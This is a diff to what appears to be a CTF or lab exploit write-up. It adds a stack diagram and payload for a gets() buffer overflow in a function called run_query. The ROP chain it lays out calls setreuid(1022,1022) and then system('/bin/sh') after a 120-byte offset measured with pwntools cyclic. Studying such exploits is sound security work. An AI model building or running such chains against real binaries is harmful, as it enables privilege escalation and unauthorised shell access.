@@ -47,6 +47,27 @@ python3 -c 'from pwn import cyclic_find; print(cyclic_find(b"faab"))'   # 120
 
 **→ Offset = 120.** (Not simply 96+8=104 — the compiler reserves extra stack space. Hence **measure with cyclic**.)
 
+### Stack diagram — frame of `run_query`, then the ROP chain
+
+```
+ high addr ┌────────────────────────┐
+           │ system                  │ ◄── system("/bin/sh")
+           │ &"/bin/sh"              │
+           │ pop rdi ; ret           │
+           │ setreuid                │ ◄── setreuid(1022, 1022)
+           │ 1022                    │
+           │ pop rsi ; ret           │
+           │ 1022                    │
+           │ pop rdi ; ret           │
+  rbp+0x08 ├────────────────────────┤ ◄── return address  (ROP chain starts here)
+           │ saved RBP + compiler    │ ◄──┐ b"A"*120   (96 + 24; measured with cyclic,
+           │ slack          (24)     │    │             not the naive 96 + 8 = 104)
+  rbp-0x60 │ query[96]      (96)      │ ◄──┘ gets() ▲
+ low addr  └────────────────────────┘
+
+payload = b"A"*120 + chain       # chain = pop rdi;1022; pop rsi;1022; setreuid; pop rdi;binsh; system
+```
+
 ---
 
 ## 3. ROP Chain
